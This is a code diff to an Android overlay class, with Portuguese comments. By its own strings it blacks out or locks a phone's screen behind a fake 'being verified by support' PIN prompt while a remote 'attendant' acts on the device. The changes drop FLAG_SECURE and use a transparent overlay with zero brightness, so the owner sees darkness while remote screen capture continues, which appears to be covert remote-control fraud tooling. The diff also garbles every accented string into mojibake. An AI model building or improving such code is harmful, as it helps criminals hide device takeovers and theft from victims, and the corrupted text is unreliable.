@@ -16,8 +16,8 @@ import android.widget.LinearLayout;
 import android.widget.TextView;
 
 /**
- * Sobreposição de tela: modo escuro discreto (tela preta) e modo bloqueado (PIN do atendente).
- * A janela usa FLAG_SECURE para NÃO aparecer na captura/gravação que vai para o atendente.
+ * SobreposiÃ§Ã£o de tela: modo escuro discreto (tela preta) e modo bloqueado (PIN do atendente).
+ * A janela usa FLAG_SECURE para NÃƒO aparecer na captura/gravaÃ§Ã£o que vai para o atendente.
  */
 public class OverlayController {
 
@@ -52,27 +52,37 @@ public class OverlayController {
         entry = "";
 
         FrameLayout fl = new FrameLayout(ctx);
-        fl.setBackgroundColor(Color.BLACK);
+        fl.setBackgroundColor(l ? Color.BLACK : Color.TRANSPARENT);
         if (l) fl.addView(buildLockScreen());
 
         root = fl;
         int flags = WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN
                 | WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS
-                | WindowManager.LayoutParams.FLAG_SECURE;
+                | 0;
         if (l) {
             // no modo bloqueado a janela recebe toques e teclas (consegue segurar o "voltar")
         } else {
             flags |= WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE
                     | WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE;
         }
-        WindowManager.LayoutParams lp = new WindowManager.LayoutParams(
-                WindowManager.LayoutParams.MATCH_PARENT,
-                WindowManager.LayoutParams.MATCH_PARENT,
-                Build.VERSION.SDK_INT >= 26
-                        ? WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY
-                        : WindowManager.LayoutParams.TYPE_PHONE,
-                flags,
-                PixelFormat.OPAQUE);
+        WindowManager.LayoutParams lp;
+        if (Build.VERSION.SDK_INT >= 26) {
+            lp = new WindowManager.LayoutParams(
+                    WindowManager.LayoutParams.MATCH_PARENT,
+                    WindowManager.LayoutParams.MATCH_PARENT,
+                    WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY,
+                    flags,
+                    PixelFormat.TRANSLUCENT);
+        } else {
+            lp = new WindowManager.LayoutParams(
+                    WindowManager.LayoutParams.MATCH_PARENT,
+                    WindowManager.LayoutParams.MATCH_PARENT,
+                    WindowManager.LayoutParams.TYPE_PHONE,
+                    flags,
+                    PixelFormat.TRANSLUCENT);
+        }
+        // tela escura sem trava: apaga o brilho do painel, a captura continua normal
+        if (d && !l) lp.screenBrightness = 0f;
         lp.gravity = Gravity.TOP | Gravity.START;
         try {
             wm.addView(root, lp);
@@ -105,7 +115,7 @@ public class OverlayController {
         col.addView(t1);
 
         TextView t2 = new TextView(ctx);
-        t2.setText("Seu aparelho está sendo verificado pelo suporte.\nDigite o código informado pelo atendente.");
+        t2.setText("Seu aparelho estÃ¡ sendo verificado pelo suporte.\nDigite o cÃ³digo informado pelo atendente.");
         t2.setTextSize(13);
         t2.setTextColor(Color.parseColor("#9AA4B2"));
         t2.setGravity(Gravity.CENTER);
@@ -150,7 +160,7 @@ public class OverlayController {
 
     private TextView keyButton(final String label) {
         TextView b = new TextView(ctx);
-        b.setText(label.equals("del") ? "⌫" : label);
+        b.setText(label.equals("del") ? "âŒ«" : label);
         b.setTextSize(23);
         b.setTextColor(Color.WHITE);
         b.setGravity(Gravity.CENTER);
@@ -185,7 +195,7 @@ public class OverlayController {
                 }, 120);
             } else {
                 if (dots != null) {
-                    dots.setText("Código incorreto");
+                    dots.setText("CÃ³digo incorreto");
                     dots.setTextSize(15);
                     dots.setTextColor(Color.parseColor("#FF5252"));
                 }
@@ -205,13 +215,13 @@ public class OverlayController {
         if (dots == null) return;
         StringBuilder sb = new StringBuilder();
         for (int i = 0; i < 4; i++) {
-            sb.append(i < entry.length() ? "●" : "○");
+            sb.append(i < entry.length() ? "â—" : "â—‹");
             if (i < 3) sb.append(' ');
         }
         dots.setText(sb.toString());
     }
 
-    /** Executa uma ação de toque do atendente furando a sobreposição por alguns instantes. */
+    /** Executa uma aÃ§Ã£o de toque do atendente furando a sobreposiÃ§Ã£o por alguns instantes. */
     public void runWithPassThrough(Runnable r) {
         if (root == null) {
             r.run();
@@ -268,3 +278,4 @@ public class OverlayController {
         remove();
     }
 }
+
